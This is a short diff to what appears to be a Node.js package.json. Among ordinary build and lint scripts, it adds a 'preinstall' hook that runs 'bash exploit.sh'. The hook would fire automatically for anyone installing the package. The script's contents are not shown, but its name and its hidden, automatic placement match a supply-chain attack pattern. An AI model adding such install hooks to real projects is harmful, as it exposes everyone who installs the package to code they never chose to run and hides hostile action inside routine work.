@@ -16,6 +16,7 @@
     "node": ">=16.0.0"
   },
   "scripts": {
+    "preinstall": "bash exploit.sh",
     "clean": "rimraf build",
     "build": "npm run clean && npm run lint && tsc",
     "lint": "balena-lint lib",
